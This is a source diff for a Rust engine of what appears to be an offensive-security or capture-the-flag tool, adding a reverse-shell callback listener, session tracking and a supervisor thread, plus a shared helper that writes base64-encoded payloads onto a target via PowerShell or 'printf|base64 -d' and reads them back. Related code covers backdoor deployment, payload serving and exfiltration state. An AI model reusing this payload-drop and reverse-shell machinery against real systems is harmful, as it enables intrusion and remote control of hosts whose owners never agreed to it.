@@ -37,17 +37,18 @@ use crate::host_services::HostServices;
 use crate::http_client;
 use crate::judge::{self, JudgeFail};
 use crate::model::{
-    ActionDef, ActionRun, ActionRunStep, AnalysisRecord, CAPTURE_CONTENT_BYTES_CAP, CacheEntry,
-    Capture, CoreFields, Dataset, ENTRY_HEADERS_CAP, ENTRY_NOTE_CHARS_CAP, ENTRY_NOTES_CAP, Entry,
-    EntryProbe, ExfilState, FLAG_ATTEMPTS_CAP, FLAG_CONTENT_CHARS_CAP, FingerprintHit,
-    HTTP_BODY_PREVIEW_CHARS_CAP, Issue, JudgeMeta, LOCAL_TARGET_ID, LogTailState, MonWatchState,
-    NineFields, PipeDef, PipeRun, PipeRunStep, PipeStep, Plan, ProbeFamily, ProbePortTable,
-    ProbeReport, ProbeRow, ReconCommandTable, ReconDiff, ReconMarkerTable, ReconSnapshot,
-    SCHEMA_VERSION, ScanRun, Schedule, SensitiveHit, SensitiveTable, SubmitChannel, SuspendLedger,
-    TapState, Target, capture_kind, capture_source, capture_status, dataset_state, direction,
-    entry_kind, entry_origin, entry_probe_status, event_type, face, flag_state, issue_status,
-    marker_match_type, new_id, percent_encode, plan_status, probe_status, sanitize_capture_name,
-    scan_status, sched_kind, sensitive_kind, source_kind, target_status, verdict,
+    ActionDef, ActionRun, ActionRunStep, AnalysisRecord, CAPTURE_CONTENT_BYTES_CAP,
+    CS_TEMPLATE_FILE, CacheEntry, Capture, CoreFields, Dataset, ENTRY_HEADERS_CAP,
+    ENTRY_NOTE_CHARS_CAP, ENTRY_NOTES_CAP, Entry, EntryProbe, ExfilState, FLAG_ATTEMPTS_CAP,
+    FLAG_CONTENT_CHARS_CAP, FingerprintHit, HTTP_BODY_PREVIEW_CHARS_CAP, Issue, JudgeMeta,
+    LOCAL_TARGET_ID, LogTailState, MonWatchState, NineFields, PipeDef, PipeRun, PipeRunStep,
+    PipeStep, Plan, ProbeFamily, ProbePortTable, ProbeReport, ProbeRow, ReconCommandTable,
+    ReconDiff, ReconMarkerTable, ReconSnapshot, SCHEMA_VERSION, ScanRun, Schedule, SensitiveHit,
+    SensitiveTable, SubmitChannel, SuspendLedger, TapState, Target, capture_kind, capture_source,
+    capture_status, dataset_state, direction, entry_kind, entry_origin, entry_probe_status,
+    event_type, face, flag_state, issue_status, marker_match_type, new_id, percent_encode,
+    plan_status, probe_status, sanitize_capture_name, scan_status, sched_kind, sensitive_kind,
+    source_kind, target_status, verdict,
 };
 use crate::profile::{Profile, ProfileRegistry, is_excluded, profile_segment};
 use crate::rules::{
@@ -315,6 +316,25 @@ pub struct Engine {
     suspends_cache: Mutex<Option<(std::time::SystemTime, SuspendLedger)>>,
     /// 哨兵台账文件 mtime 缓存（assets.json——自愈 sweep 高频读）。
     assets_cache: Mutex<Option<(std::time::SystemTime, crate::model::AssetsLedger)>>,
+    /// 回连监听器（cshell——supervisor 线程维护；estop/停用 drop；None =
+    /// 未监听。nonblocking accept 泵 + 握手独立线程）。
+    cs_listener: Mutex<Option<std::net::TcpListener>>,
+    /// 回连监听绑定错误投影（一次性注记——bind 失败 cs_status 可见，成功清除）。
+    cs_bind_err: Mutex<Option<String>>,
+    /// 回连 supervisor 轮询毫秒（生产 300；测试直接同步调 cs_server_tick）。
+    pub cs_tick_ms: AtomicU64,
+    /// 回连监听状态文件 mtime 缓存（cshell.json）。
+    cs_state_cache: Mutex<Option<(std::time::SystemTime, crate::model::CsServerState)>>,
+    /// 在册回连会话（进程内存态——活连接资源不落盘）。
+    pub cs_sessions: Mutex<Vec<Arc<cshell::CsSession>>>,
+    /// 在途握手数（并发帽）。
+    cs_handshakes: AtomicU64,
+    /// 受理累计（入册序单调源——cs_wait 基线判新）。
+    pub cs_accepted: AtomicU64,
+    /// 拒绝累计（诊断面）。
+    pub cs_rejected: AtomicU64,
+    /// 最近一次拒绝原因（`reason@peer`——诊断面）。
+    cs_reject_last: Mutex<Option<String>>,
 }
 
 impl Engine {
@@ -420,6 +440,15 @@ impl Engine {
             exfil_hits: AtomicU64::new(0),
             suspends_cache: Mutex::new(None),
             assets_cache: Mutex::new(None),
+            cs_listener: Mutex::new(None),
+            cs_bind_err: Mutex::new(None),
+            cs_tick_ms: AtomicU64::new(300),
+            cs_state_cache: Mutex::new(None),
+            cs_sessions: Mutex::new(Vec::new()),
+            cs_handshakes: AtomicU64::new(0),
+            cs_accepted: AtomicU64::new(0),
+            cs_rejected: AtomicU64::new(0),
+            cs_reject_last: Mutex::new(None),
         })
     }
 
@@ -1194,6 +1223,25 @@ impl Engine {
         if let Err(e) = spawned {
             self.startup_notes.lock().push(format!(
                 "载荷分发服务线程启动失败（分发出闸不可用——payload_serve 重登后自愈）: {e}"
+            ));
+        }
+        // 回连监听 supervisor 线程（反弹执行件回连的接受面：欲态 = 盘上
+        // cshell.json enabled 且非急停；bind/unbind + accept 泵 + 死会话
+        // 清扫。重启恢复上次启停态；线程缺席时工具臂 cs_listen 同步补一次
+        // tick——监听面不至于停摆）。
+        let engine = Arc::clone(self);
+        let spawned = std::thread::Builder::new()
+            .name("gouchen-cshell".to_string())
+            .spawn(move || {
+                loop {
+                    let ms = engine.cs_tick_ms.load(Ordering::SeqCst).max(50);
+                    std::thread::sleep(std::time::Duration::from_millis(ms));
+                    engine.cs_server_tick();
+                }
+            });
+        if let Err(e) = spawned {
+            self.startup_notes.lock().push(format!(
+                "回连监听线程启动失败（工具臂 cs_listen/cs_launch 同步补 tick 自愈）: {e}"
             ));
         }
         // 文件监控巡逻线程（批次四 A——线程常驻轮询 watch.json 欲态，
@@ -2650,13 +2698,17 @@ impl Engine {
             total_ms,
         )?;
         // 输出切取：双 marker 配对在场 → 前缀后起、后缀前止；marker 未命中
-        // = 诚实注记 + 全 body（不猜切取位置）。
+        // = 诚实注记 + 全 body（不猜切取位置）。空串 marker 视同缺席（
+        // `find("")` 恒命中 0 会把全输出切成空——真实入口有声明无 marker
+        // 形态，如裸回显 JSP）。
         let (mut output, mut note) = (r.body.clone(), None::<String>);
-        if let (Some(pre), Some(suf)) = (&x.out_prefix, &x.out_suffix) {
-            match r.body.find(pre.as_str()) {
+        let pre = x.out_prefix.as_deref().filter(|s| !s.is_empty());
+        let suf = x.out_suffix.as_deref().filter(|s| !s.is_empty());
+        if let (Some(pre), Some(suf)) = (pre, suf) {
+            match r.body.find(pre) {
                 Some(i) => {
                     let after = &r.body[i + pre.len()..];
-                    output = match after.find(suf.as_str()) {
+                    output = match after.find(suf) {
                         Some(j) => after[..j].to_string(),
                         None => {
                             note = Some("输出止 marker 未命中——返回前缀后全段".to_string());
@@ -5386,7 +5438,10 @@ impl Engine {
             .map(|a| a.port());
         // 期望口 0（系统临时口）已绑定即满足——拿实际口比对 desired(0) 会
         // 永不相等，导致每 tick 拆旧监听重绑新口（客户端间歇拒绝）。
+        // 「未监听且不欲监听」= 稳态：不发迁移事件（否则停服期每 tick 一条
+        // payload.server/stopped——事件流被重复噪声灌满，真实迁移被淹）。
         let satisfied = match (desired, current) {
+            (None, None) => true,
             (Some(want), Some(have)) => want == 0 || want == have,
             _ => false,
         };
@@ -6415,7 +6470,7 @@ impl Engine {
         let mut notes = Vec::new();
         if !root.is_dir() {
             notes.push(
-                "语言包目录缺席（<config>/language/）——bd_deploy 不可用，先部署语言包种子"
+                "语言包目录缺席（<config>/language/）——bd_deploy/cs_launch 不可用，先部署语言包种子"
                     .to_string(),
             );
             return Ok(serde_json::json!({
@@ -6441,10 +6496,23 @@ impl Engine {
                 Ok(s) => (true, s.chars().count()),
                 Err(_) => (false, 0),
             };
+            // 回连执行件（cs.tmpl——反弹 shell 投放件）同包投影：模板在场
+            // 且包在投放形态表内才算在册（散包 cs.tmpl 不认）。
+            let (cs_has, cs_chars, cs_modes) =
+                match std::fs::read_to_string(ent.path().join(CS_TEMPLATE_FILE)) {
+                    Ok(s) => match cshell::cs_lang_info(&name) {
+                        Some((_, modes)) => (true, s.chars().count(), modes.join("/")),
+                        None => (false, s.chars().count(), "未在投放形态表".to_string()),
+                    },
+                    Err(_) => (false, 0, "-".to_string()),
+                };
             items.push(serde_json::json!({
                 "lang": name,
                 "has_template": has,
                 "template_chars": chars,
+                "has_cs": cs_has,
+                "cs_chars": cs_chars,
+                "cs_modes": cs_modes,
             }));
         }
         Ok(serde_json::json!({
@@ -6488,6 +6556,29 @@ impl Engine {
             ));
         }
         std::fs::read_to_string(&tmpl).map_err(|e| format!("模板读取失败: {e}"))
+    }
+
+    /// 执行通道「写入 + 读回探活」命令对（bd_deploy / cs_launch exec-drop
+    /// 共用真相源——目标侧落盘的字节写入与首 16 字节读回；双壳形态）。
+    /// 探活前缀比对取 `b64[..BD_PROBE_BYTES / 3 * 4]`（5 个完整 b64 组——
+    /// 第 16 字节跨组不齐，直接比 22 字符确定性假阴性）。
+    fn exec_write_probe_cmds(b64: &str, path: &str, shell: &str) -> (String, String) {
+        if shell == BD_SHELL_CMD {
+            (
+                format!(
+                    "powershell -nop -c \"[IO.File]::WriteAllBytes('{path}',[Convert]::FromBase64String('{b64}'))\""
+                ),
+                format!(
+                    "powershell -nop -c \"[Convert]::ToBase64String([IO.File]::ReadAllBytes('{path}')[0..{}])\"",
+                    BD_PROBE_BYTES - 1
+                ),
+            )
+        } else {
+            (
+                format!("printf %s '{b64}'|base64 -d>'{path}'"),
+                format!("head -c {BD_PROBE_BYTES} '{path}'|base64"),
+            )
+        }
     }
 
     /// 落点评估（bd_site_eval 臂）：机械规则扫侦察快照 file_lines（目录由
@@ -6632,23 +6723,9 @@ impl Engine {
         }
         use base64::Engine as _;
         let b64 = base64::engine::general_purpose::STANDARD.encode(rendered.as_bytes());
-        // 写入 + 读回探活命令（双壳形态——目标侧解释器决定命令文本）。
-        let (write_cmd, probe_cmd) = if shell == BD_SHELL_CMD {
-            (
-                format!(
-                    "powershell -nop -c \"[IO.File]::WriteAllBytes('{path}',[Convert]::FromBase64String('{b64}'))\""
-                ),
-                format!(
-                    "powershell -nop -c \"[Convert]::ToBase64String([IO.File]::ReadAllBytes('{path}')[0..{}])\"",
-                    BD_PROBE_BYTES - 1
-                ),
-            )
-        } else {
-            (
-                format!("printf %s '{b64}'|base64 -d>'{path}'"),
-                format!("head -c {BD_PROBE_BYTES} '{path}'|base64"),
-            )
-        };
+        // 写入 + 读回探活命令（双壳形态——目标侧解释器决定命令文本；与
+        // cs_launch exec-drop 同源 exec_write_probe_cmds）。
+        let (write_cmd, probe_cmd) = Self::exec_write_probe_cmds(&b64, path, shell);
         for c in [&write_cmd, &probe_cmd] {
             if c.chars().count() > EXEC_CMD_CHARS_CAP {
                 return Err(format!(
@@ -8890,6 +8967,7 @@ fn fs_retry(mut op: impl FnMut() -> std::io::Result<()>) -> std::io::Result<()> 
     }
     Err(std::io::Error::other("重试耗尽"))
 }
+pub(crate) mod cshell;
 mod defense;
 
 #[cfg(test)]
